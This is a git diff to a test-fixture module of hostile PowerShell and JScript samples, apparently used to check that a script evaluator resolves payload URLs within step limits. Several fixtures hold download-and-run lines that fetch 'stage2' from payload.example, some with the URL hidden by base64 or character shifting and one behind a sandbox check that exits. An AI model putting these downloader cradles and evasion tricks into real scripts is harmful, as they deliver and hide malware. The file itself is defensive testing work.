@@ -137,6 +137,16 @@ Object.assign(PS, {
   'a cut loop writing ten thousand variables by iex': () => "for ($i = 0; ; $i++) { iex ('$v' + ($i % 10000) + ' = 1') }",
   'branches past four deep that call': () => 'function g { $script:x++ }; $x = 0; ' + 'if ($env:NOPE_A) { g; '.repeat(40) + '}'.repeat(40),
   'a loop on unknowns passing a value down a chain': () => '$a0 = 0; while ($env:NOPE_B) { ' + Array.from({ length: 300 }, (_, i) => '$a' + (i + 1) + ' = $a' + i + ';').join(' ') + ' $a0 = $env:NOPE_C }',
+  // Arms that put objects back, catches on errors PowerShell raises,
+  // functions arms define.
+  'an arm changing a hashtable of a hundred thousand keys, often': () => "$h = @{}; for ($i = 0; $i -lt 100000; $i++) { $h['k' + $i] = $i }; for ($j = 0; $j -lt 3000; $j++) { if ((Get-Random) -gt 5) { $h.k1 = $j } }; iex 'x'",
+  'an arm filling an ArrayList, in a loop on unknowns': () => "$l = New-Object System.Collections.ArrayList; for ($i = 0; $i -lt 50000; $i++) { [void]$l.Add($i) }; while ((Get-Random) -gt 5) { if ((Get-Random) -gt 3) { [void]$l.Add('x') } else { $l.RemoveAt(0) } }; iex 'x'",
+  'catch arms nested sixty deep': () => { let b = "$s += 'x'"; for (let l = 0; l < 60; l++) b = 'try { ' + b + "; $null = 'abc'.Substring(" + (l % 5) + ") } catch { $s += 'c' }"; return "$s = 'a'; " + b + '; iex $s'; },
+  'a try block in a function called a hundred thousand times': () => "$h = @{ k = 1 }; function f { try { $h.k = $h.k + 1; $x = [int]'q' } catch { $h.j = 1 } }; for ($i = 0; $i -lt 100000; $i++) { f }; iex 'x'",
+  'a function defined in arms, called in a loop': () => "for ($i = 0; $i -lt 30000; $i++) { if ((Get-Random) -gt 5) { function g { 'a' } } else { function g { 'b' } }; $x = g }; iex 'x'",
+  'functions redefined in nested arms a hundred deep': () => "function g { 'z' }; " + "if ((Get-Random) -gt 5) { function g { 'a' }; ".repeat(100) + '}'.repeat(100) + "; for ($i = 0; $i -lt 10000; $i++) { $x = g }; iex 'x'",
+  '.Invoke() of a block that may throw, a hundred thousand times': () => "$h = @{ k = 1 }; $sb = { $h.k = 2; $y = [int]$args[0]; $h.j = 3 }; for ($i = 0; $i -lt 100000; $i++) { $null = $sb.Invoke('q') }; iex 'x'",
+  'an object journal growing in one arm': () => "$a = @(); for ($i = 0; $i -lt 20000; $i++) { $a += ,(New-Object System.Collections.ArrayList) }; if ((Get-Random) -gt 5) { foreach ($x in $a) { [void]$x.Add(1) } }; iex 'x'",
 });
 
 const CMD = {
@@ -255,6 +265,78 @@ const JS = {
   'a cut loop writing through an unknown on every pass': { tag: 'js', src: () => 'var o = { inner: { x: 1 } }; eval("1"); for (;;) { o.n = 1; o.inner.x = 2; Math.random().y = 3; }' },
   'a megabyte of C# written with var': { tag: 'plaintext', src: () => 'using System.Net;\n' + 'var a = "x" + 1;\n'.repeat(60000) },
   'void f( with ten thousand parentheses': { tag: 'plaintext', src: () => 'eval("1");\n' + 'void f('.repeat(10000) + ')'.repeat(10000) },
+  // Values arms leave kept as one of a few; properties that may be
+  // missing; a try block followed value by value; regular expressions
+  // counted on their subject; expression arms; early returns.
+  'a cache an arm fills, read a million times': { tag: 'js', src: () => 'var c = {}; function d(i) { var v = c[i]; if (v === undefined) { v = String.fromCharCode(65 + i % 26); c[i] = v; } return v; } eval("1"); if (Math.random()) d(1); var s = ""; for (var i = 0; i < 1000000; i++) s = d(i % 5000);' },
+  'a hundred thousand keys one arm adds': { tag: 'js', src: () => 'var o = {}; eval("1"); if (Math.random()) { for (var i = 0; i < 100000; i++) o["k" + i] = i; } for (var j = 0; j < 1000; j++) { if (Math.random()) o.k1 = j; }' },
+  'values that grow one by one in a loop on unknowns': { tag: 'js', src: () => 'var x = 0, y = "a"; eval("1"); while (Math.random()) { x = Math.random() ? x + 1 : x; y = Math.random() ? y + "b" : "c" + y; if (x === 3) y = "d"; }' },
+  'a try block writing one property a million times, then may throw': { tag: 'js', src: () => 'var o = { k: 0 }; eval("1"); try { for (var i = 0; i < 1000000; i++) o.k = i; Math.foo(); } catch (e) { o.k; }' },
+  'a try block filling a big array by index, then may throw, in a loop': { tag: 'js', src: () => 'var a = []; for (var j = 0; j < 100000; j++) a.push(j); eval("1"); for (var k = 0; k < 300; k++) { try { for (var j = 0; j < 300; j++) a[j] = k; Math.foo(); } catch (e) { } }' },
+  'a regular expression with nine unbounded quantifiers on long text': { tag: 'js', src: () => 'var s = "' + 'a'.repeat(5000) + '"; eval("1"); var re = /a*a*a*a*a*a*a*a*a*b/; for (var i = 0; i < 1000; i++) re.test(s);' },
+  'a regular expression with many unbounded quantifiers on short texts, often': { tag: 'js', src: () => 'eval("1"); var re = /\\w+ *\\(\\) *{\\w+ *.+;? *}/; for (var i = 0; i < 200000; i++) re.test("function(){return x;}" + i);' },
+  'ternaries nested three hundred deep with calls': { tag: 'js', src: () => 'function g() { x++; return x; } var x = 0; eval("1"); var y = ' + 'Math.random() ? g() : '.repeat(300) + '0;' },
+  'a function returning early in a million places': { tag: 'js', src: () => 'var o = { k: 0 }; function f(i) { if (Math.random()) return i; o.k = i; if (Math.random()) return o; o.j = i; return null; } eval("1"); for (var i = 0; i < 300000; i++) f(i);' },
+  'a call through a key not known on an array of a thousand functions': { tag: 'js', src: () => 'var t = []; for (var j = 0; j < 1000; j++) t.push(function () { x++; }); var x = 0; eval("1"); for (var k = 0; k < 1000; k++) t[Math.random()]();' },
+  'sort with a comparator on a big array in a loop': { tag: 'js', src: () => 'var a = []; for (var j = 0; j < 200000; j++) a.push(j); eval("1"); for (var k = 0; k < 1000; k++) a.sort(function (p, q) { return q - p; });' },
+  'sort of half a million strings': { tag: 'js', src: () => 'var a = []; for (var j = 0; j < 500000; j++) a.push("s" + (j * 7919 % 500000)); eval("1"); a.sort(); a.sort(); a.sort();' },
+  'split with a sticky pattern on long text': { tag: 'js', src: () => 'eval("1"); var s = new Array(200000).join("a"); var r = s.split(/a[ab]*c|b/y); var q = s.split(/^a[ab]*c|b/y);' },
+  'a getter that loops, read in a loop': { tag: 'js', src: () => 'var o = {}, n = 0; Object.defineProperty(o, "x", { get: function () { var s = 0; for (var i = 0; i < 300; i++) s += i; n++; return s; } }); eval("1"); for (var i = 0; i < 100000; i++) n = o.x;' },
+  'an array no longer known converted in a loop, sixteen toStrings that loop': { tag: 'js', src: () => Array.from({ length: 16 }, (_, i) => 'function T' + i + '() {} T' + i + '.prototype.toString = function () { var s = ""; for (var i = 0; i < 300; i++) s += "a"; return s; };').join('\n') + '\nvar j = []; eval("1"); if (Math.random()) j.push(1); var t; for (var i = 0; i < 100000; i++) t = j + "";' },
+  'a reviver of sixteen in a loop': { tag: 'js', src: () => 'var k = 0, cb = []; for (var j = 0; j < 16; j++) cb.push(function (a, b) { var s = 0; for (var i = 0; i < 300; i++) s += i; k = s + j; return b; }); eval("1"); for (var i = 0; i < 100000; i++) JSON.parse("{}", cb[i % 16]);' },
+  'arguments written in a loop in a function called often': { tag: 'js', src: () => 'function f(a, b, c) { for (var i = 0; i < 100; i++) { arguments[i % 3] = i; a = b; } return a; } eval("1"); for (var k = 0; k < 30000; k++) f(1, 2, 3);' },
 };
 
-module.exports = { PS, CMD, SCAN, JS };
+// Shapes whose cost must stay linear in their nesting, each with the most
+// steps the evaluator may take on it and the value it must still resolve
+// (what follows the shape). Checked by tests/unit/script-eval-arms.test.js;
+// also timed by scripts/misc/hostile_scripts.js (`ps` / `js`).
+const nestLoops = (d, open, body) => Array.from({ length: d }, (_, i) => open(i + 1)).join('\n') + '\n' + body + '\n' + '}'.repeat(d);
+const PS_TAIL = "$u = 'http://payload.example/' + 'stage2.ps1'\niex ((New-Object Net.WebClient).DownloadString($u))";
+const JS_TAIL = "var u = 'http://payload.example/' + 'stage2.js';\nnew ActiveXObject('WScript.Shell').Run('cmd /c start ' + u);";
+const guards = (n, kw) => Array.from({ length: n }, (_, i) => "if (Test-Path 'C:\\a" + i + "') { " + kw + ' }').join('\n');
+const COST = {
+  'PS: a function with a try, called in four loops on unknowns': { lang: 'ps', maxSteps: 3000, want: "'http://payload.example/stage2.ps1'",
+    src: () => 'function F { try { G } catch { } }\n' + nestLoops(4, (i) => 'foreach ($v' + i + ' in $x.L' + i + ') {', '  F') + '\n' + PS_TAIL },
+  'PS: a function with a try, called in eight loops on unknowns': { lang: 'ps', maxSteps: 6000, want: "'http://payload.example/stage2.ps1'",
+    src: () => 'function F { param($p) try { G $p } catch { $null } }\n' + nestLoops(8, (i) => 'foreach ($v' + i + ' in $x.L' + i + ') {', '  $r = F $v1') + '\n' + PS_TAIL },
+  'PS: servers x ports x paths x retries around a download that may throw': { lang: 'ps', maxSteps: 6000, want: "'http://payload.example/stage2.ps1'",
+    src: () => "function Get-P { param($u) try { (New-Object Net.WebClient).DownloadString($u) } catch { $null } }\n$servers = (Get-Content 'C:\\cfg\\servers.txt')\n"
+      + 'foreach ($s in $servers) {\n foreach ($port in $s.Ports) {\n  foreach ($path in $s.Paths) {\n   for ($try = 0; $try -lt $s.Retries; $try++) {\n'
+      + "    $p = Get-P ('http://' + $s.Host + ':' + $port + $path)\n    if ($p) { break }\n   }\n  }\n }\n}\n"
+      + "$k = 'aHR0cDovL3BheWxvYWQuZXhhbXBsZS9zdGFnZTIucHMx'\n$u = [Text.Encoding]::ASCII.GetString([Convert]::FromBase64String($k))\niex ((New-Object Net.WebClient).DownloadString($u))" },
+  'PS: a function filling a list in a try, in four loops on unknowns': { lang: 'ps', maxSteps: 8000, want: "'http://payload.example/stage2.ps1'",
+    src: () => '$l = New-Object System.Collections.ArrayList\nfunction F { param($q) $acc = @(); try { $acc += $q.Substring(1); [void]$l.Add($q) } catch { $acc += 0 }; $acc }\n'
+      + nestLoops(4, (i) => 'foreach ($v' + i + ' in $x.L' + i + ') {', '  $r = F $v4') + '\n' + PS_TAIL },
+  'PS: twenty guards that exit': { lang: 'ps', maxSteps: 3000, want: "'http://payload.example/stage2.ps1'", src: () => guards(20, 'exit') + '\n' + PS_TAIL },
+  'PS: twenty guards that return, in a function': { lang: 'ps', maxSteps: 5000, want: "'http://payload.example/stage2.ps1'", src: () => 'function Main {\n' + guards(20, 'return') + '\n' + PS_TAIL + '\n}\nMain' },
+  'PS: twenty guards that throw': { lang: 'ps', maxSteps: 3000, want: "'http://payload.example/stage2.ps1'", src: () => guards(20, 'throw "no"') + '\n' + PS_TAIL },
+  'PS: two thousand guards that exit': { lang: 'ps', maxSteps: 60000, want: "'http://payload.example/stage2.ps1'", src: () => guards(2000, 'exit') + '\n' + PS_TAIL },
+  'JS: a function with a try, called in five loops on unknowns': { lang: 'js', maxSteps: 3000, want: "'cmd /c start http://payload.example/stage2.js'",
+    src: () => 'var x = WScript.Arguments; var o = {c: 0}; function F(a) { try { o.c = o.c + a.length; G(); } catch (e) { o.d = a; } return o; }\n'
+      + nestLoops(5, (i) => 'for (var k' + i + ' in x.L' + i + ') {', '  F(k1);') + '\n' + JS_TAIL },
+  'JS: twenty guards that return, in a function': { lang: 'js', maxSteps: 5000, want: "'cmd /c start http://payload.example/stage2.js'",
+    src: () => 'function main() {\n' + Array.from({ length: 20 }, (_, i) => 'if (WScript.Arguments.length > ' + i + ') return;').join('\n') + '\n' + JS_TAIL + '\n}\nmain();' },
+  // Shapes real code has, that must not lose what follows them: a
+  // TypeScript class with an accessor, a CommonJS header, a switch with a
+  // guard in a case, an array no longer known converted where the script
+  // has a toString of its own, a reviver.
+  'JS: a class with an accessor defined on its prototype': { lang: 'js', maxSteps: 3000, want: "'cmd /c start http://payload.example/stage2.js'",
+    src: () => 'var C = (function () { function C(s) { this.s = s; } Object.defineProperty(C.prototype, "name", { get: function () { return this.s; }, enumerable: false, configurable: true });'
+      + ' C.prototype.run = function (a) { var o = ""; for (var i = 0; i < a.length; i++) o += String.fromCharCode(a[i] - this.s); return o; }; return C; }());\n'
+      + "var exports = {}; Object.defineProperty(exports, '__esModule', { value: true }); exports.c = new C(1);\n"
+      + "var u = exports.c.run([105,117,117,113,59,48,48,113,98,122,109,112,98,101,47,102,121,98,110,113,109,102,48,116,117,98,104,102,51,47,107,116]);\n"
+      + "new ActiveXObject('WScript.Shell').Run('cmd /c start ' + u);" },
+  'JS: an array no longer known converted, a toString that calls, a reviver': { lang: 'js', maxSteps: 3000, want: "'cmd /c start http://payload.example/stage2.js'",
+    src: () => 'function U(p) { this.p = p; } U.prototype.toString = function () { return this.p.join(""); };\nvar j = []; if (WScript.Arguments.length) j.push(1); var t = j + "";\n'
+      + 'var c = JSON.parse("{}", function (k, v) { return v; });\n' + JS_TAIL },
+  'PS: a switch over values with a guard in a case': { lang: 'ps', maxSteps: 3000, want: "'http://payload.example/stage2.ps1?id=1'",
+    src: () => "$parts = @('http://', 'payload.example', '/stage2.ps1'); $u = ''\nswitch ($parts) { 'http://' { $u += $_; if (Test-Path 'C:\\sandbox') { exit } } default { $u += $_ } }\n"
+      + "$full = $u + '?id=1'\niex ((New-Object Net.WebClient).DownloadString($full))" },
+};
+for (const [name, c] of Object.entries(COST)) {
+  if (c.lang === 'ps') PS[name] = c.src;
+  else JS[name] = { tag: 'js', src: c.src };
+}
+
+module.exports = { PS, CMD, SCAN, JS, COST };
